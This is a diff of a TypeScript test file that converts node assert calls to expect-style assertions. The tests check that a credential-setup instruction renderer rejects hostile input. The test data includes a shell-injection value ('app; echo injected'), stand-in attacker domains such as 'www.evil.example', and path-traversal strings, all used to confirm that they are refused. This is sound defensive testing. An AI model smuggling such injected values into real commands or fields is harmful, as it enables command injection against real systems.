+    expect(JSON.stringify(badOwner).includes(hostile), "rejection must never echo hostile input").toBe(false);
   }
 
-  assert.deepEqual(validateBindingParameters({ ...BASE_BINDING, bindingRef: "bind~root" }), {
+  expect(validateBindingParameters({ ...BASE_BINDING, bindingRef: "bind~root" })).toStrictEqual({
     ok: false,
     error: { rejected: "invalid_parameter", field: "bindingRef" },
   });
 
   for (const traversal of [".", "..", ""]) {
-    assert.deepEqual(validateBindingParameters({ ...BASE_BINDING, repository: traversal }), {
+    expect(validateBindingParameters({ ...BASE_BINDING, repository: traversal })).toStrictEqual({
       ok: false,
       error: { rejected: "invalid_parameter", field: "binding" },
     });
@@ -784,7 +764,7 @@ test("validateBindingParameters and exported patterns refuse shell metacharacter
       actions: [{ variant: "command", text: "factory secrets set github.app_key --binding bind-gh-1" }],
     },
   );
-  assert.deepEqual(mismatchedBinding, { ok: false, error: { rejected: "invalid_parameter", field: "binding" } });
+  expect(mismatchedBinding).toStrictEqual({ ok: false, error: { rejected: "invalid_parameter", field: "binding" } });
 });
 
 // Why: plain-text helpers may be called with data from storage or views, so instructionsText and
@@ -798,51 +778,42 @@ test("instructionsText and describeDiagnosis fail closed on unvalidated hostile 
       agentReason: "Missing credential.",
     }),
   );
-  assert.throws(() => instructionsText(unvalidatedInstructions), RangeError);
+  expect(() => instructionsText(unvalidatedInstructions)).toThrow(RangeError);
 
   const unvalidatedDiagnosis: ObservationDiagnosis = JSON.parse(
     JSON.stringify({ code: "missing_permission", target: "bad target with spaces" }),
   );
-  assert.throws(() => describeDiagnosis(unvalidatedDiagnosis), RangeError);
+  expect(() => describeDiagnosis(unvalidatedDiagnosis)).toThrow(RangeError);
 });
 
 // Why: diagnosis targets come from external systems and are rendered into trusted owner prose, so
 // only code-appropriate identifier shapes are accepted and any URL or bare domain/path is refused.
 test("diagnosis targets accept only per-code identifier shapes and refuse URLs and bare domain/paths", () => {
-  assert.equal(
-    describeDiagnosis({ code: "previous_value_still_valid", target: "bind-gh-1" }),
+  expect(describeDiagnosis({ code: "previous_value_still_valid", target: "bind-gh-1" })).toBe(
     "The previous credential for bind-gh-1 is still accepted by the external system; revoke it.",
   );
-  assert.equal(
-    describeDiagnosis({ code: "repository_not_accessible", target: "acme/app" }),
+  expect(describeDiagnosis({ code: "repository_not_accessible", target: "acme/app" })).toBe(
     "Repository acme/app is not accessible to the installation.",
   );
-  assert.equal(
-    describeDiagnosis({ code: "repository_not_accessible", target: "acme/.github" }),
+  expect(describeDiagnosis({ code: "repository_not_accessible", target: "acme/.github" })).toBe(
     "Repository acme/.github is not accessible to the installation.",
   );
-  assert.equal(
-    describeDiagnosis({ code: "missing_permission", target: "pull_requests" }),
+  expect(describeDiagnosis({ code: "missing_permission", target: "pull_requests" })).toBe(
     "Missing required permission: pull_requests.",
   );
-  assert.equal(
-    describeDiagnosis({ code: "missing_permission", target: "contents:read" }),
+  expect(describeDiagnosis({ code: "missing_permission", target: "contents:read" })).toBe(
     "Missing required permission: contents:read.",
   );
-  assert.equal(
-    describeDiagnosis({ code: "missing_permission", target: "pull_requests:write" }),
+  expect(describeDiagnosis({ code: "missing_permission", target: "pull_requests:write" })).toBe(
     "Missing required permission: pull_requests:write.",
   );
-  assert.equal(
-    describeDiagnosis({ code: "excessive_permission", target: "administration:admin" }),
+  expect(describeDiagnosis({ code: "excessive_permission", target: "administration:admin" })).toBe(
     "Excessive permission granted: administration:admin; remove it.",
   );
-  assert.equal(
-    describeDiagnosis({ code: "team_not_accessible", target: "platform-core" }),
+  expect(describeDiagnosis({ code: "team_not_accessible", target: "platform-core" })).toBe(
     "Team platform-core is not accessible with the configured credential.",
   );
-  assert.equal(
-    describeDiagnosis({ code: "organization_mismatch", target: "acme-org" }),
+  expect(describeDiagnosis({ code: "organization_mismatch", target: "acme-org" })).toBe(
     "The credential does not belong to expected organization acme-org.",
   );
 
@@ -881,7 +852,7 @@ test("diagnosis targets accept only per-code identifier shapes and refuse URLs a
   ];
   for (const code of allCodes) {
     for (const target of linkTargets) {
-      assert.throws(() => describeDiagnosis({ code, target }), RangeError, `${code} must refuse ${target}`);
+      expect(() => describeDiagnosis({ code, target }), `${code} must refuse ${target}`).toThrow(RangeError);
     }
   }
 
@@ -893,26 +864,23 @@ test("diagnosis targets accept only per-code identifier shapes and refuse URLs a
       "pull_requests:write:admin",
       "evil.example:read",
     ]) {
-      assert.throws(
-        () => describeDiagnosis({ code, target: badPermission }),
+      expect(() => describeDiagnosis({ code, target: badPermission }), `${code} must refuse ${badPermission}`).toThrow(
         RangeError,
-        `${code} must refuse ${badPermission}`,
       );
     }
   }
 
   for (const code of allCodes) {
     if (code === "missing_permission" || code === "excessive_permission") continue;
-    assert.throws(
+    expect(
       () => describeDiagnosis({ code, target: "pull_requests:write" }),
-      RangeError,
       `${code} must refuse colon target`,
-    );
+    ).toThrow(RangeError);
   }
 
   for (const code of ["repository_not_accessible", "poc_protection_not_enforced"] as const) {
     for (const badRepo of ["acme/www.evil.example", "acme/WWW.evil.example"]) {
-      assert.throws(() => describeDiagnosis({ code, target: badRepo }), RangeError, `${code} must refuse ${badRepo}`);
+      expect(() => describeDiagnosis({ code, target: badRepo }), `${code} must refuse ${badRepo}`).toThrow(RangeError);
     }
   }
 
@@ -923,7 +891,7 @@ test("diagnosis targets accept only per-code identifier shapes and refuse URLs a
   const rejectedRender = renderInstructions(BASE_PREPARATION, BASE_BINDING, commandOnlyRecipe, {
     missing: [{ code: "previous_value_still_valid", target: "www.evil.example" }],
   });
-  assert.deepEqual(rejectedRender, { ok: false, error: { rejected: "invalid_instructions" } });
+  expect(rejectedRender).toStrictEqual({ ok: false, error: { rejected: "invalid_instructions" } });
 
   const unvalidatedWithSchemeTarget: Instructions = JSON.parse(
     JSON.stringify({
@@ -932,7 +900,7 @@ test("diagnosis targets accept only per-code identifier shapes and refuse URLs a
       agentReason: "Missing access.",
     }),
   );
-  assert.throws(() => instructionsText(unvalidatedWithSchemeTarget), RangeError);
+  expect(() => instructionsText(unvalidatedWithSchemeTarget)).toThrow(RangeError);
 
   const unvalidatedWithDomainPath: Instructions = JSON.parse(
     JSON.stringify({
@@ -941,7 +909,7 @@ test("diagnosis targets accept only per-code identifier shapes and refuse URLs a
       agentReason: "Missing access.",
     }),
   );
-  assert.throws(() => instructionsText(unvalidatedWithDomainPath), RangeError);
+  expect(() => instructionsText(unvalidatedWithDomainPath)).toThrow(RangeError);
 });
 
 // Why: a step may finish only on a validated met StepObservationRef belonging to that exact step;
@@ -976,50 +944,42 @@ test("nextCheck and verify_ok carry StepObservationRef and refuse another step's
     result: "met",
     observedAt,
   };
-  assert.deepEqual(decision, { action: "verify_ok", observationRef: expectedRef });
+  expect(decision).toStrictEqual({ action: "verify_ok", observationRef: expectedRef });
 
-  assert.throws(
-    () =>
-      nextCheck({
-        ...schedule,
-        stepId: "hs-1",
-        observation: metForStepB,
-        checkIndex: 0,
-        delayedNoticeSent: false,
-      }),
-    RangeError,
-  );
+  expect(() =>
+    nextCheck({
+      ...schedule,
+      stepId: "hs-1",
+      observation: metForStepB,
+      checkIndex: 0,
+      delayedNoticeSent: false,
+    }),
+  ).toThrow(RangeError);
 
   const verifying = run(openStep(STEP), [{ type: "external_observed" }]);
-  assert.throws(
-    () =>
-      stepTransition(verifying, {
-        type: "verify_ok",
-        observationRef: { ...expectedRef, stepId: "hs-2" },
-      }),
-    RangeError,
-  );
-  assert.throws(
-    () =>
-      stepTransition(verifying, {
-        type: "verify_ok",
-        observationRef: { ...expectedRef, evidenceRef: " " },
-      }),
-    RangeError,
-  );
-  assert.throws(
-    () =>
-      stepTransition(verifying, {
-        type: "verify_ok",
-        observationRef: { ...expectedRef, result: "unmet" },
-      }),
-    RangeError,
-  );
+  expect(() =>
+    stepTransition(verifying, {
+      type: "verify_ok",
+      observationRef: { ...expectedRef, stepId: "hs-2" },
+    }),
+  ).toThrow(RangeError);
+  expect(() =>
+    stepTransition(verifying, {
+      type: "verify_ok",
+      observationRef: { ...expectedRef, evidenceRef: " " },
+    }),
+  ).toThrow(RangeError);
+  expect(() =>
+    stepTransition(verifying, {
+      type: "verify_ok",
+      observationRef: { ...expectedRef, result: "unmet" },
+    }),
+  ).toThrow(RangeError);
   const finished = stepTransition(verifying, {
     type: "verify_ok",
     observationRef: expectedRef,
   });
-  assert.deepEqual(finished, {
+  expect(finished).toStrictEqual({
     ok: true,
     value: {
       state: { tag: "done", step: STEP, observationRef: expectedRef },
@@ -1036,60 +996,55 @@ test("renderInstructions requires validated binding facts and refuses missing or
     actions: [{ variant: "command", text: "factory secrets set github.app_key --binding bind-gh-1" }],
   };
   const okRes = renderInstructions(BASE_PREPARATION, BASE_BINDING, commandOnlyRecipe);
-  assert.equal(okRes.ok, true);
+  if (okRes.ok !== true) expect.unreachable();
 
   const missingBinding = renderInstructions(BASE_PREPARATION, undefined as unknown as BindingFacts, commandOnlyRecipe);
-  assert.deepEqual(missingBinding, { ok: false, error: { rejected: "invalid_parameter", field: "binding" } });
+  expect(missingBinding).toStrictEqual({ ok: false, error: { rejected: "invalid_parameter", field: "binding" } });
 
   const hostileBinding = renderInstructions(
     BASE_PREPARATION,
     { ...BASE_BINDING, repository: "app; echo injected" },
     commandOnlyRecipe,
   );
-  assert.deepEqual(hostileBinding, { ok: false, error: { rejected: "invalid_parameter", field: "binding" } });
+  expect(hostileBinding).toStrictEqual({ ok: false, error: { rejected: "invalid_parameter", field: "binding" } });
 });
 
 // Why: unknown observation variants must throw rather than return undefined, and sparse schedules
 // must be declined because JSON cannot carry holes.
 test("nextCheck throws on unknown observation variants and declines sparse arrays", () => {
   const schedule = { recheckAfterMs: [2_000, 5_000], reconcileIntervalMs: 300_000 };
-  assert.throws(
-    () =>
-      nextCheck({
-        ...schedule,
-        stepId: "hs-1",
-        observation: { variant: "unexpected" } as unknown as ExternalObservation,
-        checkIndex: 0,
-        delayedNoticeSent: false,
-      }),
-    RangeError,
-  );
+  expect(() =>
+    nextCheck({
+      ...schedule,
+      stepId: "hs-1",
+      observation: { variant: "unexpected" } as unknown as ExternalObservation,
+      checkIndex: 0,
+      delayedNoticeSent: false,
+    }),
+  ).toThrow(RangeError);
 
   const sparseRecheck: number[] = [];
   sparseRecheck[1] = 5_000;
   sparseRecheck[2] = 30_000;
-  assert.throws(
-    () =>
-      nextCheck({
+  expect(() =>
+    nextCheck({
+      stepId: "hs-1",
+      observation: {
+        variant: "not_found",
         stepId: "hs-1",
-        observation: {
-          variant: "not_found",
-          stepId: "hs-1",
-          evidenceRef: "obs-nf-1",
-          observedAt: OBSERVED_AT,
-        },
-        recheckAfterMs: sparseRecheck,
-        reconcileIntervalMs: 300_000,
-        checkIndex: 0,
-        delayedNoticeSent: false,
-      }),
-    RangeError,
-  );
+        evidenceRef: "obs-nf-1",
+        observedAt: OBSERVED_AT,
+      },
+      recheckAfterMs: sparseRecheck,
+      reconcileIntervalMs: 300_000,
+      checkIndex: 0,
+      delayedNoticeSent: false,
+    }),
+  ).toThrow(RangeError);
 
   const sparseRemind: number[] = [];
   sparseRemind[1] = HOUR;
-  assert.throws(
-    () => openStep({ stepId: "hs-1", remindAfterMs: sparseRemind as unknown as [number, ...number[]] }),
+  expect(() => openStep({ stepId: "hs-1", remindAfterMs: sparseRemind as unknown as [number, ...number[]] })).toThrow(
     RangeError,
   );
 });
